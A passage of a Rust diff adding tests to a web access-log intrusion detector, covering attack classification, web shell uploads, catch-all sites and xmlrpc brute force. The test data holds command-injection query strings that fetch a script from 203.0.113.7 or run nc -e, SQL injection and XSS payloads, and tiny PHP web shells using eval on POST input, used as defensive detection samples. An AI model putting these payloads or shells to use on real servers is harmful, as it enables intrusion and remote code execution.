+        assert!(parse_line(r#"198.51.100.4 - - [x] "\x16\x03\x01" 400 0 "-" "-""#).is_none()); // TLS on an HTTP port
     }
 
     #[test]
@@ -1701,6 +2505,41 @@ mod tests {
         let v: serde_json::Value = serde_json::from_str(&d.detail).unwrap();
         assert_eq!((v["total"].as_u64(), v["ips"][0]["ip"].as_str(), v["ips"][0]["n"].as_u64()), (Some(4), Some("91.92.93.20"), Some(4)));
         assert!(a.flush(true).is_empty()); // reset
+        std::fs::remove_dir_all(&root).ok();
+    }
+
+    #[test]
+    fn statistics_say_how_the_address_was_determined() {
+        let _g = clientip::TEST_GUARD.lock().unwrap_or_else(|e| e.into_inner());
+        clientip::set_trusted(&["172.18.0.0/16".to_string()]);
+        clientip::reset_notes();
+        let root = std::env::temp_dir().join(format!("wp-trust-{}", std::process::id()));
+        std::fs::create_dir_all(&root).unwrap();
+        let mut a = Analyzer::new(Arc::new(RecentPhp::default()));
+        a.set_sites(vec![(root.to_string_lossy().into_owned(), String::new())]);
+        let lines = [
+            // trusted proxy forwards a client: resolved
+            r#"172.18.0.1 - - [15/Nov/2026:10:00:00 +0100] "GET /.env HTTP/1.1" 404 9 "-" "x" "198.51.100.77""#,
+            // private peer that is not trusted: unknown proxy, the forwarded value is ignored
+            r#"10.9.9.9 - - [15/Nov/2026:10:00:00 +0100] "GET /.env HTTP/1.1" 404 9 "-" "x" "198.51.100.78""#,
+            // public peer with a forged forwarded field: the peer stays the client
+            r#"203.0.113.9 - - [15/Nov/2026:10:00:00 +0100] "GET /.env HTTP/1.1" 404 9 "-" "x" "8.8.8.8""#,
+        ];
+        for l in lines {
+            let mut r = parse_line(l).unwrap();
+            r.ip = clientip::apply(l, &r.ip).0;
+            a.feed(&r, "l");
+        }
+        let out = a.flush(true);
+        let Some(Out::Detect(d)) = out.first() else { panic!("no statistics") };
+        let v: serde_json::Value = serde_json::from_str(&d.detail).unwrap();
+        let by = |ip: &str| v["ips"].as_array().unwrap().iter().find(|i| i["ip"] == ip).cloned().unwrap_or_default();
+        assert_eq!(by("198.51.100.77")["trust"], "resolved");
+        assert_eq!(by("10.9.9.9")["trust"], "unknown_proxy");
+        assert!(by("198.51.100.78").is_null(), "an untrusted forwarded value is never used");
+        assert!(by("203.0.113.9")["trust"].is_null() && by("8.8.8.8").is_null());
+        assert!(clientip::noted("198.51.100.77").is_none(), "notes are reset with the statistics");
+        clientip::set_trusted(&[]);
         std::fs::remove_dir_all(&root).ok();
     }
 
@@ -1805,8 +2644,8 @@ mod tests {
             ("/wp-admin/admin-ajax.php?action=fetch_posts&id[where]=1)+AND+(SELECT+1+FROM+(SELECT(SLEEP(5)))x)--+-", "sqli"),
             ("/ping.cgi?pingIpAddress=google.fr;wget%20http://203.0.113.7/x.sh%20-O%20/tmp/x.sh", "command"),
             // CGI reading the raw query: `&` before a command is still a command
-            ("/cgi-bin/diag.cgi?1.1.1.1&wget+http://203.0.113.7/x", "command"),
-            ("/cgi-bin/diag.cgi?ip=1.1.1.1&&id", "command"),
+            ("/cgi-bin/diag.cgi?198.51.100.1&wget+http://203.0.113.7/x", "command"),
+            ("/cgi-bin/diag.cgi?ip=198.51.100.1&&id", "command"),
             // `&` encoded inside a value
             ("/?host=127.0.0.1%26cat%20x", "command"),
         ] {
@@ -1921,8 +2760,8 @@ mod tests {
         for (r, k) in [
             (line(&target, 404), "command"),
             (parse_line(php).unwrap(), "code"),
-            (line("/cgi-bin/diag.cgi?1.1.1.1&python3.8%20-c%20x", 404), "command"),
-            (line("/cgi-bin/diag.cgi?1.1.1.1&nc.traditional%20-e%20x", 404), "command"),
+            (line("/cgi-bin/diag.cgi?198.51.100.1&python3.8%20-c%20x", 404), "command"),
+            (line("/cgi-bin/diag.cgi?198.51.100.1&nc.traditional%20-e%20x", 404), "command"),
             (line("/?q=<svg&onload=confirm(1)>", 404), "xss"),
         ] {
             assert_eq!(attack_pattern_0912(&r), Some(k), "0.9.12 reference: {}?{}", r.path, r.query);
@@ -2086,6 +2925,27 @@ mod tests {
         assert_eq!(v["ips"][0]["n"].as_u64(), Some(3), "three scanner paths, the normal page does not count");
     }
 
+    /// RC3 (vhost): a server block written in ONE line is read like the multi-line form (lab case M36: no vhost was found)
+    #[test]
+    fn one_line_server_blocks_are_read() {
+        let c = "server { listen 80; server_name a.lab; root /x; }
+server { listen 80; server_name b.lab www.b.lab; root /var/www/b; access_log /var/log/nginx/b.log; } # two sites
+# server { server_name c.lab; root /no; }
+";
+        assert_eq!(parse_roots(c), vec!["/x", "/var/www/b"]);
+        assert_eq!(parse_sites(c), vec![("/x".to_string(), "a.lab".to_string()), ("/var/www/b".to_string(), "b.lab, www.b.lab".to_string())]);
+        let v = servers::parse_log_vhosts("nginx", c, "/etc/nginx");
+        assert_eq!(v, vec![("/var/log/nginx/b.log".to_string(), "b.lab".to_string())]);
+        // mixed with the multi-line form, a location block inside
+        let m = "server { listen 80; server_name m.lab; location / { root /y; } }
+server {
+  server_name n.lab;
+  root /z;
+}
+";
+        assert_eq!(parse_sites(m), vec![("/y".to_string(), "m.lab".to_string()), ("/z".to_string(), "n.lab".to_string())]);
+    }
+
     #[test]
     fn roots_from_config() {
         let c = "server {\n  server_name shop.example www.shop.example _;\n  root /var/www/shop/public;\n  location / { root $doc; }\n}\n\
@@ -2121,10 +2981,82 @@ mod tests {
             assert!(sensitive(p).is_none(), "{p}");
         }
     }
+    fn sev_of(o: &[Out]) -> Vec<(String, String)> {
+        o.iter().filter_map(|x| if let Out::Detect(d) = x { Some((d.rule.clone(), d.severity.clone())) } else { None }).collect()
+    }
+
+    #[test]
+    fn spa_catch_all_is_a_hint_not_an_alarm() {
+        // live case 18.12.2026: single page application answers every address with the same page
+        let mut a = Analyzer::new(Arc::new(RecentPhp::default()));
+        assert!(a.feed(&bf_line("GET", "/", 200, 1449, "203.0.113.5"), "l").is_empty());
+        let o = a.feed(&bf_line("GET", "/_profiler/phpinfo", 200, 1449, "198.51.100.7"), "l");
+        assert_eq!(sev_of(&o), vec![("web_sensitive_file_served".to_string(), "info".to_string())], "home page of the same size counts: hint only");
+        assert!(matches!(&o[..], [Out::Detect(d)] if d.detail.contains("Hardening")));
+        for p in ["/.env", "/phpinfo.php", "/_debugbar/open", "/info.php"] {
+            let o = a.feed(&bf_line("GET", p, 200, 1449 + 7, "198.51.100.7"), "l");
+            assert!(sev_of(&o).iter().all(|(_, s)| s == "info"), "{p}: {:?}", sev_of(&o));
+        }
+    }
+
+    #[test]
+    fn catch_all_without_home_needs_three_different_addresses() {
+        let mut a = Analyzer::new(Arc::new(RecentPhp::default()));
+        let o1 = a.feed(&bf_line("GET", "/_profiler/latest", 200, 8087, "198.51.100.7"), "l");
+        assert_eq!(sev_of(&o1)[0].1, "high", "first address alone is still reported");
+        let o2 = a.feed(&bf_line("GET", "/.env", 200, 8100, "198.51.100.7"), "l");
+        assert_eq!(sev_of(&o2)[0].1, "medium");
+        let o3 = a.feed(&bf_line("GET", "/_wdt/abc", 200, 8087, "198.51.100.7"), "l");
+        assert_eq!(sev_of(&o3), vec![("web_sensitive_file_served".to_string(), "info".to_string())]);
+        // the same address three times is no evidence
+        let mut b = Analyzer::new(Arc::new(RecentPhp::default()));
+        for ip in ["198.51.100.1", "198.51.100.2", "198.51.100.3"] {
+            b.feed(&bf_line("GET", "/_profiler/latest", 200, 8087, ip), "l");
+        }
+        assert!(!b.catchall_observe(&bf_line("GET", "/_profiler/latest", 200, 8087, "198.51.100.4"), "l"));
+    }
+
+    #[test]
+    fn real_findings_of_another_size_stay_alarms_on_a_catch_all_site() {
+        let mut a = Analyzer::new(Arc::new(RecentPhp::default()));
+        a.feed(&bf_line("GET", "/", 200, 1449, "203.0.113.5"), "l");
+        a.feed(&bf_line("GET", "/zz/.git/config", 200, 1449, "198.51.100.7"), "l"); // confirmed catch-all
+        let env = a.feed(&bf_line("GET", "/.env", 200, 800, "198.51.100.7"), "l");
+        assert_eq!(sev_of(&env)[0].1, "medium", "{:?}", sev_of(&env)); // web root unknown: not checked on disk
+        let ph = a.feed(&bf_line("GET", "/phpinfo.php", 200, 80_000, "198.51.100.7"), "l");
+        assert_eq!(sev_of(&ph)[0].0, "web_sensitive_file_served");
+        assert_ne!(sev_of(&ph)[0].1, "info");
+        let tool = a.feed(&bf_line("GET", "/_ignition/health-check", 200, 120, "198.51.100.7"), "l");
+        assert_eq!(sev_of(&tool)[0].1, "high");
+        // other website: no evidence carried over
+        let other = a.feed(&parse_line(r#"other.example:443 198.51.100.7 - - [10/Dec/2026:12:00:00 +0100] "GET /_profiler/x HTTP/1.1" 200 1449 "-" "x""#).unwrap(), "l2");
+        assert_eq!(sev_of(&other)[0].1, "high");
+    }
+
+    #[test]
+    fn catch_all_memory_is_bounded() {
+        let mut a = Analyzer::new(Arc::new(RecentPhp::default()));
+        for i in 0..2000 {
+            a.catchall_observe(&bf_line("GET", "/.env", 200, 100 + i * 200, "198.51.100.7"), &format!("site{}", i % 800));
+        }
+        assert!(a.catchall.len() <= 500 && a.catchall.values().all(|v| v.len() <= 6 && v.iter().all(|c| c.paths.len() <= 8)));
+        let r = bf_line("GET", "/.env", 200, 900_000, "198.51.100.7");
+        assert!(!a.catchall_observe(&r, "big"), "large answers are never a catch-all");
+    }
+
     #[test]
     fn exposed_tools_are_reported_when_they_answer() {
         for p in ["/_ignition/health-check", "/_ignition/execute-solution", "/_debugbar/open", "/_profiler/latest", "/app_dev.php/login", "/telescope/requests", "/horizon", "/typo3/install.php", "/index.php/_ignition/health-check"] {
             assert!(exposed_tool(p).is_some(), "{p}");
+        }
+        // 0.9.19: real dashboards, also under a short prefix; content pages named like the tool are no dashboard
+        for p in ["/horizon/dashboard", "/horizon/api/stats", "/telescope/telescope-api/requests", "/admin/horizon", "/admin/horizon/", "/ops/telescope/queries",
+            "/Horizon", "/app/horizon/dashboard"] {
+            assert!(exposed_tool(p).is_some(), "{p}");
+        }
+        for p in ["/en/trips/coast/sights/horizon/", "/de/horizon/", "/en-gb/telescope", "/travel/spain/costa-dorada/horizon",
+            "/trips/horizon/report.html", "/shop/telescope/accessories-2026"] {
+            assert!(exposed_tool(p).is_none(), "{p}");
         }
         for p in ["/", "/blog/ignition-switch", "/horizons-of-tech", "/telescopes.html", "/typo3/index.php", "/wp-login.php", "/profiler-tips", "/app_development.php"] {
             assert!(exposed_tool(p).is_none(), "{p}");
@@ -2305,6 +3237,85 @@ mod tests {
         r404.status = 404;
         r404.ip = "198.51.100.2".into();
         assert!(a.feed(&r404, "x").is_empty());
+    }
+
+    fn php_get(path: &str, ip: &str) -> Req {
+        parse_line(&format!(r#"{ip} - - [16/Nov/2026:14:52:38 +0100] "GET {path} HTTP/1.1" 200 5000 "-" "x""#)).unwrap()
+    }
+    fn detects(a: &mut Analyzer, r: &Req) -> Vec<(String, String)> {
+        a.feed(r, "l").into_iter().filter_map(|o| if let Out::Detect(d) = o { Some((d.rule, d.severity)) } else { None }).collect()
+    }
+
+    #[test]
+    fn core_update_is_no_web_shell_but_upload_shell_stays_sharp() {
+        // review N1: a core update recreates wp-login.php/index.php (and many files); visitors request them afterwards
+        let recent = Arc::new(RecentPhp::default());
+        recent.note("/var/www/blog/wp-login.php", "php-fpm8.2");
+        recent.note("/var/www/blog/index.php", "php-fpm8.2");
+        recent.note("/var/www/blog/wp-content/plugins/foo/index.php", "php-fpm8.2");
+        for i in 0..40 {
+            recent.note(&format!("/var/www/blog/wp-includes/file{i}.php"), "php-fpm8.2");
+        }
+        recent.note("/var/www/blog/wp-content/uploads/2026/12/shell.php", "php-fpm8.2");
+        let mut a = Analyzer::new(recent.clone());
+        a.roots = vec!["/var/www/blog".to_string()];
+        assert!(detects(&mut a, &php_get("/wp-login.php", "198.51.100.20")).is_empty(), "core update, visitor");
+        assert!(detects(&mut a, &php_get("/index.php", "198.51.100.21")).is_empty(), "core update, visitor");
+        assert!(detects(&mut a, &php_get("/wp-includes/file3.php", "198.51.100.22")).is_empty(), "part of the update");
+        // exact path: /index.php is not the plugin's index.php
+        assert!(detects(&mut a, &php_get("/index.php", "198.51.100.23")).is_empty());
+        // the real web shell in the upload folder
+        let d = detects(&mut a, &php_get("/wp-content/uploads/2026/12/shell.php", "198.51.100.24"));
+        assert_eq!(d, vec![("web_new_php_accessed".to_string(), "critical".to_string())]);
+        // unknown webroots: a standard name is never "new" (cannot be verified), the upload shell stays
+        let mut b = Analyzer::new(recent.clone());
+        assert!(detects(&mut b, &php_get("/wp-login.php", "198.51.100.25")).is_empty());
+        assert_eq!(detects(&mut b, &php_get("/wp-content/uploads/2026/12/shell.php", "198.51.100.26")).len(), 1);
+    }
+
+    #[test]
+    fn single_new_plugin_file_is_found_by_its_exact_path_only() {
+        let recent = Arc::new(RecentPhp::default());
+        recent.note("/var/www/blog/wp-content/plugins/foo/run.php", "php-fpm8.2");
+        let mut a = Analyzer::new(recent.clone());
+        a.roots = vec!["/var/www/blog".to_string()];
+        assert_eq!(detects(&mut a, &php_get("/wp-content/plugins/foo/run.php", "198.51.100.30")).len(), 1);
+        // the same ending under another path or another site is not the file
+        assert!(detects(&mut a, &php_get("/run.php", "198.51.100.31")).is_empty());
+        assert!(detects(&mut a, &php_get("/foo/run.php", "198.51.100.32")).is_empty());
+        // a single new index.php in a plugin (no mass change) is still found by its exact path
+        recent.note("/var/www/blog/wp-content/plugins/bar/index.php", "php-fpm8.2");
+        assert_eq!(detects(&mut a, &php_get("/wp-content/plugins/bar/index.php", "198.51.100.33")).len(), 1);
+    }
+
+    #[test]
+    fn xmlrpc_single_wrong_logins_count_but_not_for_real_clients() {
+        // review N6: wp.getUsersBlogs with a wrong password = HTTP 200 and a small fault XML
+        let x = |ip: &str, size: u32| parse_line(&format!(r#"{ip} - - [16/Nov/2026:14:52:38 +0100] "POST /xmlrpc.php HTTP/1.1" 200 {size} "-" "x""#)).unwrap();
+        let fails = |outs: Vec<Out>| -> u32 { outs.into_iter().filter_map(|o| if let Out::Login(l) = o { Some(l) } else { None }).filter(|l| !l.success).map(|l| l.count).sum() };
+        let mut o = Vec::new();
+        let mut a = Analyzer::new(Arc::new(RecentPhp::default()));
+        for _ in 0..25 {
+            o.extend(a.feed(&x("198.51.100.50", 412), "l"));
+        }
+        o.extend(a.flush(true));
+        assert_eq!(fails(std::mem::take(&mut o)), 25, "brute force through xmlrpc is still seen");
+        // an app/Jetpack gets other answers (successful calls) in between: its small answers never count
+        let mut b = Analyzer::new(Arc::new(RecentPhp::default()));
+        o.extend(b.feed(&x("198.51.100.51", 1800), "l"));
+        for _ in 0..25 {
+            o.extend(b.feed(&x("198.51.100.51", 412), "l"));
+        }
+        o.extend(b.flush(true));
+        assert_eq!(fails(std::mem::take(&mut o)), 0);
+        // other sizes (tiny pingback answers, mid-sized lists) are no fault answers
+        let mut c = Analyzer::new(Arc::new(RecentPhp::default()));
+        for _ in 0..25 {
+            o.extend(c.feed(&x("198.51.100.52", 190), "l"));
+            o.extend(c.feed(&x("198.51.100.52", 3000), "l"));
+        }
+        o.extend(c.flush(true));
+        assert_eq!(fails(std::mem::take(&mut o)), 0);
     }
 
     #[test]
@@ -2553,8 +3564,8 @@ mod tests {
         r.save(f.to_str().unwrap());
         let r2 = RecentPhp::default();
         r2.load(f.to_str().unwrap());
-        assert!(r2.find("/x.php").is_some());
-        assert!(r2.find("/etc/x.php").is_none());
+        assert!(r2.find("/x.php", &[]).is_some());
+        assert!(r2.find("/etc/x.php", &[]).is_none());
         let _ = std::fs::remove_file(f);
     }
 
@@ -2676,6 +3687,7 @@ mod tests {
         let found = servers::Found {
             servers: vec![servers::Server { name: "apache".into(), logs: vec![p("link.log"), p("c_access_log"), p("missing.log")], ..Default::default() }],
             sites: vec![],
+            ..Default::default()
         };
         let (logs, srv) = discover_from(&[p("a.log"), p("not-yet.log")], &[p("b.log")], &found);
         assert_eq!(logs, vec![p("a.log"), p("b.log"), p("c_access_log")], "manual first, the same file once, only existing files");
@@ -2711,5 +3723,406 @@ mod tests {
         std::fs::remove_file(&f).unwrap();
         assert!(t.lines().is_empty() && t.gone, "log removed → look again");
         std::fs::remove_dir_all(&dir).ok();
+    }
+}
+
+#[cfg(test)]
+mod log_time_tests {
+    use super::*;
+
+    #[test]
+    fn the_log_time_is_read_with_its_zone() {
+        // the Apache documentation example: 10/Oct/2000:13:55:36 -0700 = 2000-10-10T20:55:36Z
+        assert_eq!(log_time_ms(r#"127.0.0.1 - frank [10/Oct/2000:13:55:36 -0700] "GET /a.gif HTTP/1.0" 200 2326"#), 971_211_336_000);
+        assert_eq!(parse_line(r#"vhost.example:443 203.0.113.5 - - [15/Nov/2026:10:00:00 +0100] "GET / HTTP/1.1" 200 5 "-" "x""#).unwrap().ts_ms, 1_794_733_200_000 - 0);
+        // leap day, UTC
+        assert_eq!(log_time_ms(r#"198.51.100.4 - - [29/Feb/2024:00:00:01 +0000] "GET / HTTP/1.1" 200 1"#), 1_709_164_801_000);
+        // not readable: 0, never a guess
+        for bad in ["", "no time here", r#"198.51.100.4 - - [xx/Foo/2026:10:00:00 +0000] "GET / HTTP/1.1" 200 1"#, r#"198.51.100.4 - - [15/Nov/2026:25:00:00 +0000] "GET / HTTP/1.1" 200 1"#, r#"198.51.100.4 - - [15/Nov/1960:10:00:00 +0000] "GET / HTTP/1.1" 200 1"#] {
+            assert_eq!(log_time_ms(bad), 0, "{bad}");
+        }
+    }
+}
+
+/// Cost per access-log line of the pieces that run in the standard build (review M2, 0.9.20). Run by hand:
+/// `cargo test --release -p tyrosd-source-weblog per_line_cost -- --ignored --nocapture`
+#[cfg(test)]
+mod per_line_cost {
+    use super::*;
+    use std::time::Instant;
+
+    fn t<F: FnMut(&str)>(name: &str, lines: &[String], mut f: F) {
+        // warm up, then three passes; the best one counts
+        for l in lines.iter().take(2000) {
+            f(l);
+        }
+        let mut best = f64::MAX;
+        for _ in 0..3 {
+            let s = Instant::now();
+            for l in lines {
+                f(l);
+            }
+            best = best.min(s.elapsed().as_secs_f64() * 1e6 / lines.len() as f64);
+        }
+        println!("{name:<42} {best:8.3} us/line");
+    }
+
+    #[test]
+    #[ignore]
+    fn per_line_cost() {
+        let paths = ["/", "/index.php", "/wp-content/themes/x/style.css", "/shop/product-123", "/api/v1/items?id=5", "/.env", "/wp-login.php", "/robots.txt"];
+        let mut plain = Vec::new();
+        let mut fwd = Vec::new();
+        for i in 0..20_000usize {
+            let p = paths[i % paths.len()];
+            let ip = format!("198.51.{}.{}", (i / 250) % 250, i % 250);
+            plain.push(format!(r#"{ip} - - [15/Nov/2026:10:00:{:02} +0100] "GET {p} HTTP/1.1" 200 {} "https://example.org/" "Mozilla/5.0 (X11; Linux x86_64) AppleWebKit/537.36 Chrome/120 Safari/537.36""#, i % 60, 500 + i % 7000));
+            fwd.push(format!(r#"{ip} - - [15/Nov/2026:10:00:{:02} +0100] "GET {p} HTTP/1.1" 200 {} "https://example.org/" "Mozilla/5.0 (X11; Linux x86_64) AppleWebKit/537.36 Chrome/120 Safari/537.36" "203.0.113.{}""#, i % 60, 500 + i % 7000, i % 200));
+        }
+        t("parse_line (combined)", &plain, |l| {
+            std::hint::black_box(parse_line(l));
+        });
+        t("log_time_ms", &plain, |l| {
+            std::hint::black_box(log_time_ms(l));
+        });
+        t("clientip::apply (combined, no proxy)", &plain, |l| {
+            std::hint::black_box(clientip::apply(l, "198.51.100.9"));
+        });
+        t("clientip::apply (with XFF field, untrusted)", &fwd, |l| {
+            std::hint::black_box(clientip::apply(l, "198.51.100.9"));
+        });
+        let reqs: Vec<Req> = plain.iter().filter_map(|l| parse_line(l)).collect();
+        let n = reqs.len();
+        let mut i = 0;
+        let rl: Vec<String> = (0..n).map(|k| k.to_string()).collect();
+        t("attack_pattern", &rl, |_| {
+            i = (i + 1) % n;
+            std::hint::black_box(attack_pattern(&reqs[i]));
+        });
+        let mut i = 0;
+        t("legacy_flagged (removed from default path)", &rl, |_| {
+            i = (i + 1) % n;
+            std::hint::black_box(legacy_flagged(&reqs[i], &[]));
+        });
+        let mut i = 0;
+        t("share::note", &rl, |_| {
+            i = (i + 1) % n;
+            share::note(&reqs[i], false);
+        });
+        let mut a = Analyzer::new(Arc::new(RecentPhp::default()));
+        let mut i = 0;
+        t("Analyzer::feed_checked (whole, incl. catchall)", &rl, |_| {
+            i = (i + 1) % n;
+            std::hint::black_box(a.feed_checked(&reqs[i], "l", None));
+        });
+        let mut i = 0;
+        t("admin_sources::endpoint_class (0.9.21)", &rl, |_| {
+            i = (i + 1) % n;
+            std::hint::black_box(admin_sources::endpoint_class(&reqs[i]));
+        });
+        let mut a = Analyzer::new(Arc::new(RecentPhp::default()));
+        let mut i = 0;
+        t("catchall_observe alone", &rl, |_| {
+            i = (i + 1) % n;
+            std::hint::black_box(a.catchall_observe(&reqs[i], "site"));
+        });
+    }
+}
+
+#[cfg(test)]
+mod upload_post_tests {
+    use super::*;
+
+    fn post(path: &str, ip: &str) -> Req {
+        parse_line(&format!(r#"{ip} - - [15/Nov/2026:10:00:00 +0100] "POST {path} HTTP/1.1" 200 33 "-" "x""#)).unwrap()
+    }
+
+    fn severity(a: &mut Analyzer, r: &Req) -> String {
+        let out = a.feed(r, "l");
+        out.iter().find_map(|o| match o { Out::Detect(d) if d.rule == "web_post_php_upload_dir" => Some(d.severity.clone()), _ => None }).unwrap_or_else(|| panic!("no upload alarm in {out:?}"))
+    }
+
+    fn make(root: &std::path::Path, rel: &str, age_days: u64) {
+        let p = root.join(rel);
+        std::fs::create_dir_all(p.parent().unwrap()).unwrap();
+        std::fs::write(&p, "<?php ?>").unwrap();
+        let t = std::time::SystemTime::now() - Duration::from_secs(age_days * 86400);
+        std::fs::File::options().write(true).open(&p).unwrap().set_modified(t).unwrap();
+    }
+
+    #[test]
+    fn unusual_names_are_found_and_plugin_scripts_are_not() {
+        for p in ["/uploads/a.php", "/uploads/1.php", "/uploads/x.phtml", "/uploads/x.phar", "/uploads/logo.png.php", "/uploads/.hidden.php", "/uploads/c99.php", "/uploads/wso-2.php", "/uploads/x.pht"] {
+            assert!(unusual_php_name(p).is_some(), "{p}");
+        }
+        // weak hints alone decide nothing
+        for p in ["/uploads/a1b2c3d4e5f6.php", "/files/FileManager.php", "/tmp/cmd.php", "/files/upload.php", "/uploads/server/php/upload.php", "/uploads/mini.php"] {
+            assert_eq!(unusual_php_name(p), None, "{p}");
+            assert!(weak_php_name(p), "{p}");
+        }
+        for p in ["/wp-content/uploads/woocommerce_uploads/connector.php", "/uploads/gallery-handler.php", "/uploads/sendmail.php", "/uploads/up_load.php", "/media/catalog/import.php", "/uploads/index.php", "/uploads/quotes.php"] {
+            assert_eq!(unusual_php_name(p), None, "{p}");
+        }
+    }
+
+    /// Review 2026-12-19 M3: the head of the file decides, the modification time (set by the attacker) only ever adds a reason for "high"
+    #[test]
+    fn upload_post_looks_at_the_head_of_the_file() {
+        let root = std::env::temp_dir().join(format!("upc-{}", std::process::id()));
+        let w = |rel: &str, body: &str| {
+            make(&root, rel, 400);
+            std::fs::write(root.join(rel), body).unwrap();
+            let t = std::time::SystemTime::now() - Duration::from_secs(400 * 86400);
+            std::fs::File::options().write(true).open(root.join(rel)).unwrap().set_modified(t).unwrap();
+        };
+        w("uploads/wp-cache.php", "<?php @eval($_POST[1]);");
+        w("uploads/class.php", "<?php\n$x = base64_decode ( $_REQUEST[a] ); ");
+        w("uploads/config.php", "<?php\n// plugin config\nreturn [\"a\" => 1];\n$db->exec(\"select 1\"); $r = Foo::system(1); $evaluate = 1; $y = my_exec(2);");
+        w("files/upload.php", "<?php\n// jQuery File Upload handler\nclass UploadHandler { function post() { return move_uploaded_file($a, $b); } }");
+        w("files/upload2.php", "<?php\n// handler\n@System(\"id\");");
+        let big = format!("<?php\n{}\neval($_POST[x]);", "// padding\n".repeat(600));
+        w("uploads/padded.php", &big);
+        let mut a = Analyzer::new(Arc::new(RecentPhp::default()));
+        a.roots = vec![root.to_string_lossy().into_owned()];
+        let mut sev = |p: &str, ip: &str| severity(&mut a, &post(p, ip));
+        // old files (mtime 400 days: the attacker can fake that) with shell calls in the head: high
+        assert_eq!(sev("/uploads/wp-cache.php", "203.0.113.21"), "high");
+        assert_eq!(sev("/uploads/class.php", "203.0.113.22"), "high");
+        assert_eq!(sev("/files/upload2.php", "203.0.113.23"), "high");
+        // ordinary old files with a clean head (method calls, longer names, `upload` in the name): medium
+        assert_eq!(sev("/uploads/config.php", "203.0.113.24"), "medium");
+        assert_eq!(sev("/files/upload.php", "203.0.113.25"), "medium");
+        // KNOWN LIMIT: the call sits behind the first 4 KiB
+        assert_eq!(sev("/uploads/padded.php", "203.0.113.26"), "medium");
+        // not a regular file: never read (a FIFO would block); unreadable head = no hint
+        assert_eq!(php_content_hint(std::path::Path::new("/nonexistent/x.php")), None);
+        assert_eq!(php_content_hint(&root), None);
+        std::fs::remove_dir_all(&root).ok();
+    }
+
+    /// Review M1: "medium" only for an existing OLD file with an ordinary name; everything else stays "high" as in 0.9.19
+    #[test]
+    fn upload_post_keeps_high_unless_the_file_is_old_and_ordinary() {
+        let root = std::env::temp_dir().join(format!("up-{}", std::process::id()));
+        make(&root, "wp-content/uploads/plug/handler.php", 400);
+        make(&root, "wp-content/uploads/plug/young.php", 3);
+        make(&root, "wp-content/uploads/plug/c99.php", 400);
+        make(&root, "wp-content/uploads/plug/edge.php", 14);
+        let rs = vec![root.to_string_lossy().into_owned()];
+        let mut a = Analyzer::new(Arc::new(RecentPhp::default()));
+        a.roots = rs.clone();
+        // old, ordinary name, exists: medium (a connector script)
+        assert_eq!(severity(&mut a, &post("/wp-content/uploads/plug/handler.php", "203.0.113.1")), "medium");
+        // young file the agent did not see being created (git deploy, missed event): high
+        assert_eq!(severity(&mut a, &post("/wp-content/uploads/plug/young.php", "203.0.113.2")), "high");
+        // exactly at the limit counts as old; one day less does not
+        assert_eq!(severity(&mut a, &post("/wp-content/uploads/plug/edge.php", "203.0.113.3")), "medium");
+        // old but a shell name: high
+        assert_eq!(severity(&mut a, &post("/wp-content/uploads/plug/c99.php", "203.0.113.4")), "high");
+        // file not found under any webroot: cannot be looked at: high
+        assert_eq!(severity(&mut a, &post("/wp-content/uploads/plug/gone.php", "203.0.113.5")), "high");
+        // webroot unknown: high
+        let mut b = Analyzer::new(Arc::new(RecentPhp::default()));
+        assert_eq!(severity(&mut b, &post("/wp-content/uploads/plug/handler.php", "203.0.113.6")), "high");
+        // seen being created by the agent: high, whatever the age
+        let recent = Arc::new(RecentPhp::default());
+        recent.files.lock().unwrap().insert(format!("{}/wp-content/uploads/plug/handler.php", root.to_string_lossy()), (now_s(), "php-fpm".to_string()));
+        let mut c = Analyzer::new(recent);
+        c.roots = rs;
+        assert_eq!(severity(&mut c, &post("/wp-content/uploads/plug/handler.php", "203.0.113.7")), "high");
+        // the evidence says why
+        let mut d = Analyzer::new(Arc::new(RecentPhp::default()));
+        d.roots = vec![root.to_string_lossy().into_owned()];
+        let out = d.feed(&post("/wp-content/uploads/plug/handler.php", "203.0.113.8"), "l");
+        let Out::Detect(x) = &out[0] else { panic!() };
+        assert!(x.detail.contains("file_check: old_file_400d"), "{}", x.detail);
+        std::fs::remove_dir_all(&root).ok();
+    }
+}
+
+#[cfg(test)]
+mod xmlrpc_multicall_tests {
+    use super::*;
+
+    fn post(ip: &str, st: u16, size: u64, ua: &str) -> Req {
+        Req { vhost: "a.lab".into(), ip: ip.into(), method: "POST".into(), path: "/xmlrpc.php".into(), query: String::new(), status: st, size, ua: ua.into(), ts_ms: 0 }
+    }
+
+    fn marks(az: &mut Analyzer, ip: &str) -> bool {
+        az.probes.get(ip).is_some_and(|p| p.paths.keys().any(|k| k.starts_with("[attack:bruteforce]")))
+    }
+
+    #[test]
+    fn five_mid_size_answers_count_as_a_burst_only_with_the_switch_on() {
+        let mut az = Analyzer::new(Arc::new(RecentPhp::default()));
+        set_xmlrpc_multicall(false);
+        for _ in 0..6 {
+            az.note_login_attempt(&post("203.0.113.5", 200, 2500, "python-requests"));
+        }
+        assert!(!marks(&mut az, "203.0.113.5"), "switch off: one attempt per request as before");
+        set_xmlrpc_multicall(true);
+        for i in 0..5 {
+            az.note_login_attempt(&post("203.0.113.6", 200, 2500, "python-requests"));
+            assert_eq!(marks(&mut az, "203.0.113.6"), i == 4, "the 5th answer within 10 minutes");
+        }
+        exemptions();
+        set_xmlrpc_multicall(false);
+    }
+
+    /// (called by the test above: the switch is a process-wide flag, so the cases run one after the other)
+    fn exemptions() {
+        let mut az = Analyzer::new(Arc::new(RecentPhp::default()));
+        set_xmlrpc_multicall(true);
+        for _ in 0..8 {
+            az.note_login_attempt(&post("203.0.113.7", 200, 2500, "Jetpack by WordPress.com"));
+            az.note_login_attempt(&post("203.0.113.8", 200, 250, "x")); // fault size: the older rule's business
+            az.note_login_attempt(&post("203.0.113.9", 200, 9000, "x")); // large answers: the older rule's business
+        }
+        assert!(!marks(&mut az, "203.0.113.7"), "management tool");
+        // refused once in the window: exempt
+        az.note_login_attempt(&post("203.0.113.10", 403, 300, "x"));
+        for _ in 0..8 {
+            az.note_login_attempt(&post("203.0.113.10", 200, 2500, "x"));
+        }
+        assert!(!marks(&mut az, "203.0.113.10"));
+        // confirmed login: exempt
+        az.legit_login.insert("203.0.113.11".into(), Instant::now());
+        for _ in 0..8 {
+            az.note_login_attempt(&post("203.0.113.11", 200, 2500, "x"));
+        }
+        assert!(!marks(&mut az, "203.0.113.11"));
+        set_xmlrpc_multicall(false);
+    }
+}
+
+/// 0.9.21 (learning from a customer case, 21.12.2026): admin login from a new source, through the whole analyzer with real log lines
+#[cfg(test)]
+mod admin_new_source_tests {
+    use super::*;
+
